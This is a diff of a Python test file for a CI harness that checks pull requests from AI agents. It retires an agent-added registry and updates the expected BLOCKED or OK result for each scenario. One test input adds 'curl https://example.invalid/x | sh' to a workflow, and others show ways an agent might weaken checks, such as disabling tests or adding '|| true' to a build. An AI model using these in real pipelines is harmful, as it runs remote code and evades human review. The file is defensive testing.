@@ -264,38 +264,12 @@ jobs:
           build-mode: none
       - uses: github/codeql-action/analyze@2222222222222222222222222222222222222222 # v1
 """
-# D14 (owner decision 23 Dec 2026): every check, rule or code scanning job an agent adds needs its own
-# new harness/config/agent-added.yml entry, added today and backlog_blocks_from exactly 56 days later.
-REGISTRY = "harness/config/agent-added.yml"
+# 4.0.0-beta.7 (PR D): the D14 registry (agent-added.yml) is retired. A scan job an agent adds has no hold, and a
+# new check or rule is a beta check under harness/beta/ (a core addition is refused).
 _TODAY = datetime.now(timezone.utc).date()
 
 
-def registry(checks=(), rules=(), scans=(), added=None, days: int = 56) -> str:
-    """An agent-added.yml text: checks are ids, rules (check, rule id), scans (workflow, [languages])."""
-    a = added or _TODAY
-    d = f"added: {a.isoformat()}, backlog_blocks_from: {(a + timedelta(days=days)).isoformat()}"
-    def section(name, items):
-        return [f"{name}:"] + items if items else [f"{name}: []"]
-    out = ["version: 1"]
-    out += section("checks", [f"  - {{ check: {c}, {d} }}" for c in checks])
-    out += section("rules", [f"  - {{ check: {c}, rule: {r}, {d} }}" for c, r in rules])
-    out += section("scans", [f"  - {{ workflow: {w}, languages: [{', '.join(ls)}], {d} }}" for w, ls in scans])
-    return "\n".join(out) + "\n"
-
-
-def window_for(base: dict, head: dict) -> dict:
-    """{REGISTRY: text} with one agent-added.yml entry per code scanning job (workflow, language) the
-    head adds to the base ({} when it adds none): what the agent must write with such a change (D14)."""
-    from harnesslib import agentadded  # noqa: PLC0415
-    scans: dict = {}
-    for rel, text in head.items():
-        if rel.startswith(".github/workflows/") and text is not None:
-            for w, lang in sorted(agentadded.scans_of(text, rel) - agentadded.scans_of(base.get(rel), rel)):
-                scans.setdefault(w, []).append(lang)
-    return {REGISTRY: registry(scans=sorted(scans.items()))} if scans else {}
-
-
-ADD_KW = dict(base_files=HX_BASE, central=True, category="harness-fix", go_ahead=True, may_change=(ADD_WF, REGISTRY))
+ADD_KW = dict(base_files=HX_BASE, central=True, category="harness-fix", go_ahead=True, may_change=(ADD_WF,))
 
 # GATE-4 (4.0.0 FXR2): the harness repo's own result parsers and scanner settings.
 HX_PARSER = "def parse_gitleaks(text):\n    return [line for line in text.splitlines() if line]\n"
@@ -305,7 +279,7 @@ HX_SCOPE = dict(HX_BASE, **{"harness/lib/harnesslib/scanners.py": HX_PARSER,
                              "harness/requirements.txt": "pyyaml==6.0.1\n",
                              "harness/config/checks.yml": HX_BASE_CHECKS + "skip_allowlist: []\n"})
 
-# D14: a Semgrep rule file of an existing check (PR-05, the ABP guard rules).
+# A Semgrep rule file of an existing check (PR-05, the ABP guard rules).
 HX_RULE_FILE = "harness/github/pr-gate/PR-05-abp-guard/rules/abp.yml"
 HX_RULE_TEXT = "rules:\n  - id: harness-abp-old\n    pattern: old()\n    message: old\n    languages: [csharp]\n    severity: ERROR\n"
 HX_RULE_NEW = "  - id: harness-abp-new\n    pattern: new()\n    message: new\n    languages: [csharp]\n    severity: ERROR\n"
@@ -336,19 +310,18 @@ BETA_CHECK = {BETA_FRAG: beta_fragment(),
 HX_BETA = dict(HX_BASE, **{BETA_FRAG: beta_fragment()})
 NEW_GATE = dict(central=True, category="new-gate", go_ahead=True)
 HARNESS_FIX_BETA = dict(central=True, category="harness-fix", go_ahead=True,
-                        may_change=("harness/beta/**", "harness/config/checks.yml", REGISTRY))
+                        may_change=("harness/beta/**", "harness/config/checks.yml"))
 HARNESS_FIX_CHECKS = dict(central=True, category="harness-fix", go_ahead=True, may_change=("harness/config/checks.yml",))
 
 # name -> (expected "BLOCKED:<reason>" or "OK", run_botpr keyword arguments)
 SCENARIOS = {
     "botpr-workflow-edit": ("BLOCKED:protected_path", dict(base_files=DEP_BASE, edits={
         ".github/workflows/build.yml": BUILD_WF.replace("dotnet build", "dotnet build || true")})),
-    # Control: a listed language added to an existing scan job, with the go-ahead, the May change line
-    # naming the workflow and the registry, and the scan's own agent-added.yml entry.
+    # Control: a listed language added to an existing scan job, with the go-ahead and the May change line
+    # naming the workflow (no hold: 4.0.0-beta.7).
     "botpr-codescan-value-goahead": ("OK", dict(base_files=dict(HX_BASE, **{CODESCAN_WF: CODESCAN_OK}), central=True,
-                                                category="new-gate", go_ahead=True, may_change=(CODESCAN_WF, REGISTRY), edits={
-        CODESCAN_WF: CODESCAN_OK.replace("language: [ruby]", "language: [ruby, javascript]"),
-        REGISTRY: registry(scans=[(CODESCAN_WF, ["javascript"])])})),
+                                                category="new-gate", go_ahead=True, may_change=(CODESCAN_WF,), edits={
+        CODESCAN_WF: CODESCAN_OK.replace("language: [ruby]", "language: [ruby, javascript]")})),
     "botpr-codescan-run-step": ("BLOCKED:protected_path", dict(base_files=HX_BASE, central=True, category="new-gate", go_ahead=True, edits={
         ".github/workflows/codescan.yml": CODESCAN.replace("language: [lang-a]", "language: [lang-a, lang-b]")
         + "      - run: echo hi\n"})),
@@ -398,9 +371,10 @@ SCENARIOS = {
         "harness/lib/harnesslib/aggregate.py": "def verdict(rows):\n    return False\n"})),
     "botpr-new-gate-changes-existing": ("BLOCKED:outside_category", dict(base_files=HX_BASE, central=True, category="new-gate", go_ahead=True, edits={
         "harness/lib/harnesslib/newcheck.py": "X = 0\n"})),
-    "botpr-new-gate-adds-check-ok": ("OK", dict(base_files=HX_BASE, central=True, category="new-gate", go_ahead=True, edits={
+    # 4.0.0-beta.7 (PR D): a new core check entry is refused; an agent's new check is a beta check.
+    "botpr-new-gate-adds-core-check": ("BLOCKED:outside_category", dict(base_files=HX_BASE, central=True, category="new-gate",
+                                                                        go_ahead=True, edits={
         "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: PR-99, owner: a, job: build }\n",
-        REGISTRY: registry(checks=["PR-99"]),
         "harness/lib/harnesslib/newgate.py": "def run():\n    return 0\n",
         "harness/tests/test_newgate.py": "def test_run():\n    assert True\n"})),
     "botpr-codescan-dependency-fix": ("BLOCKED:protected_path", dict(base_files=HX_BASE, central=True, category="dependency-fix", go_ahead=True, edits={
@@ -422,7 +396,7 @@ SCENARIOS = {
     # Round 13, I4: the harness's own requirements decide what the Group 2 venvs install; agent-locked.
     "botpr-dependency-fix-harness-requirements-locked": ("BLOCKED:protected_path", dict(base_files=HX_SCOPE, central=True, edits={
         "harness/requirements.txt": "pyyaml==6.0.2\n"})),
-    "botpr-additive-new-workflow-ok": ("OK", dict(ADD_KW, edits={ADD_WF: ADDITIVE, REGISTRY: registry(scans=[(ADD_WF, ["ruby"])])})),
+    "botpr-additive-new-workflow-ok": ("OK", dict(ADD_KW, edits={ADD_WF: ADDITIVE})),
     "botpr-additive-run-step": ("BLOCKED:protected_path", dict(ADD_KW, edits={
         ADD_WF: ADDITIVE + "      - run: curl https://example.invalid/x | sh\n"})),
     "botpr-additive-checkout-ref": ("BLOCKED:protected_path", dict(ADD_KW, edits={
@@ -433,20 +407,23 @@ SCENARIOS = {
         ADD_WF: ADDITIVE})),
     "botpr-additive-step-removed": ("BLOCKED:protected_path", dict(ADD_KW, base_files=dict(HX_BASE, **{ADD_WF: ADDITIVE}), edits={
         ADD_WF: ADDITIVE.replace("      - uses: github/codeql-action/analyze@2222222222222222222222222222222222222222 # v1\n", "")})),
-    # D14: what an agent adds starts as block-new, with its own agent-added.yml entry.
+    # 4.0.0-beta.7 (PR D): a new rule in a core rule file is refused (a new rule is a beta check), with or without
+    # a window: a graduated rule's window (harness/config/rules.d) is agent-locked, a person's.
     "botpr-agent-rule-no-window": ("BLOCKED:outside_category", dict(base_files=HX_RULES, central=True, category="new-gate",
                                                                     go_ahead=True, edits={HX_RULE_FILE: HX_RULE_TEXT + HX_RULE_NEW})),
-    "botpr-agent-window-for-existing-rule": ("BLOCKED:check_weakened", dict(base_files=HX_RULES, central=True, category="new-gate",
-                                                                            go_ahead=True, edits={
-        REGISTRY: registry(rules=[("PR-05", "harness-abp-old")])})),
-    "botpr-agent-window-not-56-days": ("BLOCKED:outside_category", dict(base_files=HX_RULES, central=True, category="new-gate",
-                                                                        go_ahead=True, edits={
-        HX_RULE_FILE: HX_RULE_TEXT + HX_RULE_NEW, REGISTRY: registry(rules=[("PR-05", "harness-abp-new")], days=120)})),
     "botpr-agent-gitleaks-rule": ("BLOCKED:protected_path", dict(base_files=HX_SCOPE, central=True, category="new-gate",
                                                                  go_ahead=True, edits={
         "harness/github/pr-gate/PR-04-gitleaks/gitleaks.toml": HX_GITLEAKS + '\n[[rules]]\nid = "r2"\nregex = "y"\n'})),
-    "botpr-agent-rule-with-window": ("OK", dict(base_files=HX_RULES, central=True, category="new-gate", go_ahead=True, edits={
-        HX_RULE_FILE: HX_RULE_TEXT + HX_RULE_NEW, REGISTRY: registry(rules=[("PR-05", "harness-abp-new")])})),
+    "botpr-agent-rule-with-window": ("BLOCKED:protected_path", dict(base_files=HX_RULES, central=True, category="new-gate",
+                                                                    go_ahead=True, edits={
+        HX_RULE_FILE: HX_RULE_TEXT + HX_RULE_NEW,
+        "harness/config/rules.d/B-NEWRULE.yml": f"id: B-NEWRULE\ncheck: PR-05\nadded: {_TODAY.isoformat()}\nrules: [harness-abp-new]\n"})),
+    "botpr-agent-core-checkov-check": ("BLOCKED:outside_category", dict(base_files=HX_BASE, central=True, category="new-gate",
+                                                                        go_ahead=True, edits={
+        "harness/github/pr-gate/PR-07-checkov/custom-checks/new_check.py":
+            'from checkov.arm.base_resource_check import BaseResourceCheck\n\n\nclass C(BaseResourceCheck):\n'
+            '    def __init__(self) -> None:\n        super().__init__(name="n", id="HX_NEW_ONE", categories=(), '
+            'supported_resources=("Microsoft.KeyVault/vaults",))\n\n\ncheck = C()\n'})),
     # Review of #325 (FR12-1, FR12-2): tests switched off with no skip word, and new-gate changing existing code.
     "botpr-missing-test-global-alias": ("BLOCKED:check_weakened", dict(base_files=DEP_BASE, category="missing-test", edits={
         "tests/App.Tests/TokenTests.cs": "/* usings */ global using FactAttribute = System.ObsoleteAttribute;\n"
@@ -500,24 +477,19 @@ SCENARIOS = {
     "botpr-beta-edits-existing": ("BLOCKED:outside_category", dict(base_files=HX_BETA, edits={
         BETA_FRAG: beta_fragment(name="Renamed")}, **HARNESS_FIX_BETA)),
     "botpr-agent-graduates-beta": ("BLOCKED:outside_category", dict(base_files=HX_BETA, edits={
-        BETA_FRAG: None, "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: B-NEWCHECK, owner: a, job: build }\n",
-        REGISTRY: registry(checks=["B-NEWCHECK"])}, **HARNESS_FIX_BETA)),
+        BETA_FRAG: None, "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: B-NEWCHECK, owner: a, job: build }\n"},
+        **HARNESS_FIX_BETA)),
     "botpr-agent-entry-warn-until": ("BLOCKED:outside_category", dict(base_files=HX_BASE, edits={
         "harness/config/checks.yml": HX_BASE_CHECKS + f"      - {{ id: PR-99, owner: a, job: build, added: {_TODAY.isoformat()}, "
-                                     f"warn_until: {(_TODAY + timedelta(days=30)).isoformat()} }}\n",
-        REGISTRY: registry(checks=["PR-99"])}, **NEW_GATE)),
+                                     f"warn_until: {(_TODAY + timedelta(days=30)).isoformat()} }}\n"}, **NEW_GATE)),
     "botpr-agent-entry-bad-id": ("BLOCKED:outside_category", dict(base_files=HX_BASE, edits={
-        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: 'PR 99', owner: a, job: build }\n",
-        REGISTRY: registry(checks=["'PR 99'"])}, **NEW_GATE)),
+        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: 'PR 99', owner: a, job: build }\n"}, **NEW_GATE)),
     "botpr-agent-entry-light": ("BLOCKED:outside_category", dict(base_files=HX_BASE, edits={
-        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: PR-99, owner: a, job: build, mode: light }\n",
-        REGISTRY: registry(checks=["PR-99"])}, **NEW_GATE)),
+        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: PR-99, owner: a, job: build, mode: light }\n"}, **NEW_GATE)),
     "botpr-agent-entry-stage": ("BLOCKED:outside_category", dict(base_files=HX_BASE, edits={
-        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: PR-99, owner: a, job: build, stage: core }\n",
-        REGISTRY: registry(checks=["PR-99"])}, **NEW_GATE)),
+        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: PR-99, owner: a, job: build, stage: core }\n"}, **NEW_GATE)),
     "botpr-agent-entry-beta-id": ("BLOCKED:outside_category", dict(base_files=HX_BETA, edits={
-        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: B-NEWCHECK, owner: a, job: build }\n",
-        REGISTRY: registry(checks=["B-NEWCHECK"])}, **NEW_GATE)),
+        "harness/config/checks.yml": HX_BASE_CHECKS + "      - { id: B-NEWCHECK, owner: a, job: build }\n"}, **NEW_GATE)),
     # The registry weaken rules as an agent refusal (harness-fix on an existing checks.yml entry).
     "botpr-agent-warn-until-added": ("BLOCKED:check_weakened", dict(base_files=HX_BASE, edits={
         "harness/config/checks.yml": HX_BASE_CHECKS.replace("job: build }", f"job: build, added: {_TODAY.isoformat()}, "
